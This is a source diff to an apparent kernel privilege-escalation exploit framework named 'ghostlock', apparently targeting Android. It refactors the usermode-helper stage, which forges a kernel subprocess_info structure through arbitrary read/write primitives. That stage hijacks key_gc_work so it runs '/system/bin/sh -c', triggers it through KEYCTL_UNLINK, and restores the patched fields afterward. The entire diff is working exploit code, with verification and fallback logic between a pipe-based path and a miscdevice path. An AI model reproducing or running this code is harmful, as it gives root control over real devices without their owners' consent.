@@ -820,6 +820,44 @@ namespace ghostlock::session::backend {
             return true;
         }
 
+        /* umh_core_io adapter over the misc carrier fd pair. The UMH driver
+         * addresses host slots in image-runtime VA space and scratch aliases
+         * in direct-map space; map only the host VA span to its direct-map
+         * alias and pass already direct-map addresses through. */
+        struct UmhMiscIoCtx {
+            int32_t fd_c;
+            int32_t fd_d;
+            uintptr_t host_img_va;
+            uintptr_t host_direct;
+            uintptr_t host_span;
+        };
+
+        uintptr_t umh_misc_target(const UmhMiscIoCtx *c, uint64_t addr) {
+            if (addr >= c->host_img_va && addr - c->host_img_va < c->host_span) {
+                return c->host_direct +
+                       static_cast<uintptr_t>(addr - c->host_img_va);
+            }
+            return static_cast<uintptr_t>(addr);
+        }
+
+        int umh_misc_read64(void *ctx, uint64_t addr, uint64_t *out) {
+            auto *c = static_cast<UmhMiscIoCtx *>(ctx);
+            uintptr_t val = 0;
+            if (!c || !out ||
+                !carrier_read(c->fd_c, c->fd_d, umh_misc_target(c, addr), &val))
+                return -1;
+            *out = static_cast<uint64_t>(val);
+            return 0;
+        }
+
+        int umh_misc_write64(void *ctx, uint64_t addr, uint64_t value) {
+            auto *c = static_cast<UmhMiscIoCtx *>(ctx);
+            if (!c || !carrier_write(c->fd_c, c->fd_d, umh_misc_target(c, addr),
+                                     static_cast<uintptr_t>(value)))
+                return -1;
+            return 0;
+        }
+
         template <class M>
         StageResult umh_stage(ExploitSession &session, VictimChain &chain) {
             (void)chain;
@@ -1093,19 +1131,12 @@ namespace ghostlock::session::backend {
              * to external re-entry. key_gc_work is quiet and triggerable by
              * us; without a restorable key_gc host we refuse cleanly and the
              * normal routes handle root. */
-            const profile::UmhHostFacts *host = nullptr;
-            const char *host_name = "key_gc";
-            if (umh.key_gc.symbol.has_value() && umh.key_gc.symbol.value() != 0 &&
-                umh.key_gc.restorable.value_or(0) == 1) {
-                host = &umh.key_gc;
-            }
-            if (host == nullptr) {
+            if (!umh_core_host_restorable(&umh.core)) {
                 pr_warning("umh stage: no restorable key_gc host in profile; refusing UMH before carrier work\n");
                 stop_threads();
                 return StageResult::Failed;
             }
-            const uint64_t host_off = required(host->symbol);
-            pr_info("umh stage: host=%s text_base=0x%016zx path=0x%016zx\n", host_name,
+            pr_info("umh stage: host=key_gc text_base=0x%016zx path=0x%016zx\n",
                     text_base, path);
 
             /* --- the page carrier: miscdevice/simple_attr -------------------
@@ -1744,13 +1775,6 @@ namespace ghostlock::session::backend {
             pr_info("umh stage: residue cut %s (lock=0x%zx task=0x%zx)\n",
                     cut ? "ok" : "incomplete", fake_lock_addr, fake_task_addr);
 
-            /* Host fields through the carrier, zero-valued first and func
-             * last, so a work item that runs mid-sequence never calls the
-             * helper with a half-built subprocess_info. The argv array and the
-             * forged completion live in the profile's anchor scratch. */
-            const auto host_target = [&](uint32_t offset) {
-                return data_alias(host_off + offset);
-            };
             const auto restore_list = [&]() {
                 if (!carrier_write(fdc, fdd, misc_target, head)) {
                     pr_warning("umh stage: list restore failed errno=%d; "
@@ -1759,96 +1783,6 @@ namespace ghostlock::session::backend {
                     return false;
                 }
                 return true;
-            };
-            /* Captured and restored in slots[] order. work.func FIRST: restore only runs
-             * after the complete==0 barrier (or on pre-trigger patch failure
-             * where no work was queued), so kernel field writes are already
-             * done. Restoring the callback pointer first closes external
-             * re-queueing in one write instead of after 7 other writes. */
-            struct HostSlot {
-                uint32_t offset;
-                const char *desc;
-                uintptr_t live;
-            };
-            std::vector<HostSlot> slots = {
-                {required(umh.work_func), "umh restore func", 0},
-                {required(umh.sub_envp), "umh restore envp", 0},
-                {required(umh.sub_wait), "umh restore wait", 0},
-                {required(umh.sub_init), "umh restore init", 0},
-                {required(umh.sub_cleanup), "umh restore cleanup", 0},
-                {required(umh.sub_complete), "umh restore complete", 0},
-                {required(umh.sub_path), "umh restore path", 0},
-                {required(umh.sub_argv), "umh restore argv", 0},
-            };
-            /* Fail closed before ANY host write: an absent original means the
-             * static `.data` neighbour cannot be restored by the profile, and
-             * leaving it modified must never happen (issue #95). */
-            const bool profile_restorable =
-                    host->restorable.value_or(0) == 1 && host->func.has_value() &&
-                    host->complete.has_value() && host->path.has_value() &&
-                    host->argv.has_value() && host->envp.has_value() &&
-                    host->wait.has_value() && host->init.has_value() &&
-                    host->cleanup.has_value();
-            if (!profile_restorable) {
-                pr_warning("umh stage: host=%s not restorable by profile; "
-                           "refusing before any write (host untouched)\n",
-                           host_name);
-                (void) restore_list();
-                clear_carrier_release();
-                stop_threads();
-                master.reset();
-                return StageResult::Failed;
-            }
-            /* Capture LIVE originals via carrier_read (exact 64-bit bits, not
-             * on-disk offsets) so restore writes back exactly what was there. */
-            bool live_ok = true;
-            for (auto &s : slots) {
-                if (!carrier_read(fdc, fdd, host_target(s.offset), &s.live)) {
-                    pr_warning("umh stage: live original read failed for %s\n",
-                               s.desc);
-                    live_ok = false;
-                    break;
-                }
-            }
-            if (!live_ok) {
-                pr_warning("umh stage: refusing hijack, host untouched\n");
-                (void) restore_list();
-                clear_carrier_release();
-                stop_threads();
-                master.reset();
-                return StageResult::Failed;
-            }
-
-            bool ok = true;
-            const auto cw = [&](uintptr_t target, uintptr_t value, const char *desc) {
-                if (!carrier_write(fdc, fdd, target, value)) {
-                    pr_warning("umh stage: carrier %s failed errno=%d\n", desc,
-                               errno);
-                    return false;
-                }
-                /* The engine's own read is the write's verification: a carrier
-                 * that stores but cannot read back the value is not trusted
-                 * with the next field. */
-                uintptr_t got = 0;
-                if (!carrier_read(fdc, fdd, target, &got) || got != value) {
-                    pr_warning("umh stage: carrier %s readback mismatch "
-                               "want=0x%zx got=0x%zx\n", desc,
-                               static_cast<size_t>(value),
-                               static_cast<size_t>(got));
-                    return false;
-                }
-                pr_info("[T+%.0fms] umh carrier %s ok verified\n",
-                        attack::timer_ms(), desc);
-                return true;
-            };
-            const auto restore_host = [&]() {
-                bool all_ok = true;
-                /* Never short-circuit: every field is attempted even if an
-                 * earlier restore write failed verification. */
-                for (const auto &s : slots)
-                    if (!cw(host_target(s.offset), s.live, s.desc))
-                        all_ok = false;
-                return all_ok;
             };
             /* Bounds check: string region +0x400..+0x440 must stay inside the
              * anchor window and clear of W1's +0x100 window. */
@@ -1872,98 +1806,53 @@ namespace ghostlock::session::backend {
                     return StageResult::Failed;
                 }
             }
-            const auto cw_str = [&](uintptr_t dst, const std::string &text, const char *desc) {
-                std::string b = text;
-                b.push_back('\0');
-                while (b.size() % 8 != 0) b.push_back('\0');
-                for (size_t i = 0; i < b.size(); i += 8) {
-                    uint64_t w = 0;
-                    std::memcpy(&w, b.data() + i, 8);
-                    if (!cw(dst + i, w, desc)) return false;
-                }
-                return true;
-            };
+
+            UmhMiscIoCtx misc_ctx{fdc, fdd,
+                                 static_cast<uintptr_t>(text_base) + umh.core.host.symbol,
+                                 data_alias(umh.core.host.symbol), 0x100};
+            umh_core_io io{&misc_ctx, &umh_misc_read64, &umh_misc_write64};
+            bool strings_ok = true;
             if (!lab_insert_only) {
-                ok = ok && cw_str(data_alias(*scratch + kStrPathOff), "/system/bin/sh", "umh str path");
-                ok = ok && cw_str(data_alias(*scratch + kStrArg1Off), "-c", "umh str arg1");
-                ok = ok && cw_str(data_alias(*scratch + kStrDotOff), dot, "umh str dot");
-            }
-            ok = ok && cw(data_alias(*scratch + kArgvOff), arg0, "umh argv0");
-            ok = ok && cw(data_alias(*scratch + kArgvOff + 8), arg1, "umh argv1");
-            ok = ok && cw(data_alias(*scratch + kArgvOff + 16), arg2, "umh argv2");
-            ok = ok && cw(data_alias(*scratch + kArgvOff + 24), 0, "umh argv3 null");
-            const uintptr_t list =
-                    data_alias(*scratch + kCompOff + required(umh.comp_task_list));
-            ok = ok && cw(data_alias(*scratch + kCompOff + required(umh.comp_task_list)),
-                          list, "umh comp.next");
-            ok = ok && cw(data_alias(*scratch + kCompOff + required(umh.comp_task_list) + 8),
-                          list, "umh comp.prev");
-            ok = ok && cw(host_target(required(umh.sub_envp)), 0, "umh envp");
-            ok = ok && cw(host_target(required(umh.sub_wait)), 0, "umh wait");
-            ok = ok && cw(host_target(required(umh.sub_init)), 0, "umh init");
-            ok = ok && cw(host_target(required(umh.sub_cleanup)), 0, "umh cleanup");
-            ok = ok && cw(host_target(required(umh.sub_complete)), comp_alias,
-                          "umh complete");
-            ok = ok && cw(host_target(required(umh.sub_path)), path, "umh path");
-            ok = ok && cw(host_target(required(umh.sub_argv)), argv_alias, "umh argv");
-            ok = ok && cw(host_target(required(umh.work_func)),
-                          text_base + required(umh.exec_work), "umh func");
-
-            if (!ok) {
-                pr_warning("umh stage: hijack incomplete; not triggering\n");
-                if (!restore_host())
-                    pr_error("umh stage: host restore unverified after partial "
-                             "patch; kernel state dirty — reboot before reuse\n");
-                (void) restore_list();
-                clear_carrier_release();
-                stop_threads();
-                master.reset();
-                return StageResult::Failed;
+                strings_ok =
+                    umh_core_write_cstr(&io, data_alias(*scratch + kStrPathOff), "/system/bin/sh") == 0 &&
+                    umh_core_write_cstr(&io, data_alias(*scratch + kStrArg1Off), "-c") == 0 &&
+                    umh_core_write_cstr(&io, data_alias(*scratch + kStrDotOff), dot) == 0;
             }
 
-            /* KEYCTL_UNLINK queues key_gc_work immediately (KEYCTL_REVOKE only
-             * arms the key_gc_timer). In-process: never from a child whose
-             * keyring teardown can re-queue key_gc_work mid-run. */
-            const bool triggered = umh_core_trigger_key_gc() != 0;
-            pr_info("umh stage: key_gc trigger ok=%d\n", triggered ? 1 : 0);
-            /* Kernel-touch barrier: umh_complete's xchg(&complete, NULL) is the
-             * last store to sub_info before the kernel thread returns into
-             * userspace. Watching it become 0 via carrier_read (independent of
-             * any marker file or script write permission) means restore below
-             * cannot race the kernel thread on borrowed fields. */
-            bool kernel_done = false;
-            if (triggered) {
-                for (int32_t i = 0; i < 400; i++) {
-                    uintptr_t cur = 1;
-                    if (carrier_read(fdc, fdd, host_target(required(umh.sub_complete)), &cur) &&
-                        cur == 0) {
-                        kernel_done = true;
-                        break;
-                    }
-                    usleep(10000);
-                }
-                if (kernel_done) usleep(1000);
-                __sync_synchronize();
-            }
-            const bool host_restored = restore_host();
+            umh_core_facts core = umh.core;
+            umh_core_params params{};
+            params.text_base = text_base;
+            params.path = path;
+            params.arg0 = arg0;
+            params.arg1 = arg1;
+            params.arg2 = arg2;
+            params.argv_alias = argv_alias;
+            params.comp_alias = comp_alias;
+            params.envp_alias = 0;
+
+            const int erc = strings_ok ? umh_core_execute(&io, &core, &params)
+                                       : UMH_CORE_PATCH_FAILED;
             (void) restore_list();
             clear_carrier_release();
             stop_threads();
-            if (!host_restored) {
+            if (erc == UMH_CORE_RESTORE_DIRTY) {
                 pr_error("umh stage: host restore unverified; kernel state "
                          "dirty — reboot before further runs\n");
                 master.reset();
                 attack::timer_mark("handoff incomplete");
                 return StageResult::Failed;
             }
-            if (!triggered) {
+            if (erc != UMH_CORE_OK) {
                 master.reset();
-                pr_warning("umh: trigger did not fire; failing without probing\n");
-                return StageResult::Failed;
-            }
-            if (!kernel_done) {
-                master.reset();
-                pr_warning("umh stage: completion barrier timed out; host restored verified\n");
+                if (erc == UMH_CORE_BARRIER_TIMEOUT)
+                    pr_warning("umh stage: completion barrier timed out; host restored verified\n");
+                else if (erc == UMH_CORE_REFUSED)
+                    pr_warning("umh stage: host not restorable; refused before host write\n");
+                else if (erc == UMH_CORE_TRIGGER_FAILED)
+                    pr_warning("umh: trigger did not fire; failing without probing\n");
+                else
+                    pr_warning("umh stage: hijack incomplete; host restored\n");
+                attack::timer_mark("handoff incomplete");
                 return StageResult::Failed;
             }
             pr_info("umh stage: kernel umh thread finished sub_info writes; host restored\n");
@@ -2030,45 +1919,6 @@ namespace ghostlock::session::backend {
          * docs/analysis/pipe-rw-carrier-plan.md. The legacy miscdevice carrier
          * stays below as the fallback: this returns nullopt whenever the pipe
          * cannot take over before any persistent state changed. */
-        bool umh_core_fill(const profile::UmhFacts &umh,
-                           const profile::UmhHostFacts &host,
-                           umh_core_facts *out) {
-            if (!umh.exec_work || !umh.work_func || !umh.sub_complete ||
-                !umh.sub_path || !umh.sub_argv || !umh.sub_envp ||
-                !umh.sub_wait || !umh.sub_init || !umh.sub_cleanup ||
-                !umh.comp_task_list || !host.symbol) {
-                return false;
-            }
-            *out = umh_core_facts{};
-            out->exec_work = *umh.exec_work;
-            out->work_func = *umh.work_func;
-            out->sub_complete = *umh.sub_complete;
-            out->sub_path = *umh.sub_path;
-            out->sub_argv = *umh.sub_argv;
-            out->sub_envp = *umh.sub_envp;
-            out->sub_wait = *umh.sub_wait;
-            out->sub_init = *umh.sub_init;
-            out->sub_cleanup = *umh.sub_cleanup;
-            out->comp_task_list = *umh.comp_task_list;
-            out->host.symbol = *host.symbol;
-            out->host.restorable = host.restorable.value_or(0);
-            const auto set = [&](int field, const std::optional<uint64_t> &value) {
-                if (value.has_value()) {
-                    out->host.has[field] = 1;
-                    out->host.original[field] = *value;
-                }
-            };
-            set(UMH_FIELD_FUNC, host.func);
-            set(UMH_FIELD_COMPLETE, host.complete);
-            set(UMH_FIELD_PATH, host.path);
-            set(UMH_FIELD_ARGV, host.argv);
-            set(UMH_FIELD_ENVP, host.envp);
-            set(UMH_FIELD_WAIT, host.wait);
-            set(UMH_FIELD_INIT, host.init);
-            set(UMH_FIELD_CLEANUP, host.cleanup);
-            return true;
-        }
-
         int umh_pipe_read64(void *ctx, uint64_t addr, uint64_t *out) {
             return pipe_rw_read64(static_cast<pipe_rw *>(ctx), addr, out) == 0
                        ? 0
@@ -2307,25 +2157,14 @@ namespace ghostlock::session::backend {
                 arg2 = comm_c.task.load() + comm_off;
             }
 
-            const profile::UmhHostFacts *host = nullptr;
-            const char *host_name = "key_gc";
-            if (umh.key_gc.symbol.has_value() && umh.key_gc.symbol.value() != 0 &&
-                umh.key_gc.restorable.value_or(0) == 1) {
-                host = &umh.key_gc;
-            }
-            if (host == nullptr) {
+            umh_core_facts core = umh.core;
+            if (!umh_core_host_restorable(&core)) {
                 pr_warning("umh pipe: no restorable key_gc host in profile; declining pipe path\n");
                 stop_threads();
                 return std::nullopt;
             }
-            umh_core_facts core{};
-            if (!umh_core_fill(umh, *host, &core)) {
-                pr_warning("umh pipe: host facts incomplete; legacy carrier\n");
-                stop_threads();
-                return std::nullopt;
-            }
-            pr_info("umh pipe: host=%s text_base=0x%016zx path=0x%016zx\n",
-                    host_name, text_base, path);
+            pr_info("umh pipe: host=key_gc text_base=0x%016zx path=0x%016zx\n",
+                    text_base, path);
 
             /* --- marker verification through the delivery oracle ------------
              * A candidate page must read our magic through the sysctl entry
@@ -2426,48 +2265,47 @@ namespace ghostlock::session::backend {
 
             /* --- the forged subprocess_info through the pipe --------------- */
             const umh_core_io io{&prw, &umh_pipe_read64, &umh_pipe_write64};
-            const int qrc = umh_core_queue(&io, &core, text_base, path, arg0, arg1, arg2,
-                                           argv_alias, comp_alias, 0);
-            if (qrc != 0) {
-                if (qrc == -2)
-                    pr_warning("umh pipe: host not restorable by profile; refusing before any host write\n");
-                else
-                    pr_warning("umh pipe: host patch failed; restoring\n");
-                if (umh_core_restore(&io, &core, text_base) < 0) {
-                    pr_error("umh pipe: host restore unverified; parking (reboot required)\n");
-                    for (;;) pause();
-                }
+            umh_core_params params{};
+            params.text_base = text_base;
+            params.path = path;
+            params.arg0 = arg0;
+            params.arg1 = arg1;
+            params.arg2 = arg2;
+            params.argv_alias = argv_alias;
+            params.comp_alias = comp_alias;
+            params.envp_alias = 0;
+            const int erc = umh_core_execute(&io, &core, &params);
+            if (erc == UMH_CORE_REFUSED) {
+                pr_warning("umh pipe: host not restorable by profile; refusing before any host write\n");
                 if (pipe_rw_restore(&prw) != 0) {
                     pr_error("umh pipe: bufs restore failed; parking\n");
                     for (;;) pause();
                 }
                 stop_threads();
                 master.reset();
-                if (qrc == -2) return std::nullopt; /* host untouched; try misc carrier */
+                return std::nullopt; /* host untouched; try misc carrier */
+            }
+            if (erc != UMH_CORE_OK && erc != UMH_CORE_BARRIER_TIMEOUT) {
+                if (erc == UMH_CORE_PATCH_FAILED)
+                    pr_warning("umh pipe: host patch failed; restored\n");
+                if (pipe_rw_restore(&prw) != 0) {
+                    pr_error("umh pipe: bufs restore failed; parking\n");
+                    for (;;) pause();
+                }
+                stop_threads();
+                master.reset();
+                if (erc == UMH_CORE_RESTORE_DIRTY)
+                    pr_error("umh pipe: host restore unverified; kernel state "
+                             "dirty — reboot before further runs\n");
+                else if (erc == UMH_CORE_TRIGGER_FAILED)
+                    pr_warning("umh: trigger did not fire; failing without probing\n");
                 return StageResult::Failed;
             }
-            /* KEYCTL_UNLINK drops the key's last ref so key_put queues
-             * key_gc_work immediately (REVOKE only arms key_gc_timer). */
-            const bool triggered = umh_core_trigger_key_gc() != 0;
-            if (!triggered)
-                pr_warning("umh pipe: key_gc trigger failed\n");
-            const int core_rc = umh_core_restore(&io, &core, text_base);
             if (pipe_rw_restore(&prw) != 0) {
                 pr_error("umh pipe: bufs restore failed; parking\n");
                 for (;;) pause();
             }
             stop_threads();
-            if (core_rc != 0) {
-                master.reset();
-                pr_error("umh pipe: host restore unverified; kernel state "
-                         "dirty — reboot before further runs\n");
-                return StageResult::Failed;
-            }
-            if (!triggered) {
-                master.reset();
-                pr_warning("umh: trigger did not fire; failing without probing\n");
-                return StageResult::Failed;
-            }
             attack::timer_mark("umh helper ran");
             HandoffPollPolicy handoff_policy;
             const auto or_default = [](uint32_t value, uint32_t fallback) {
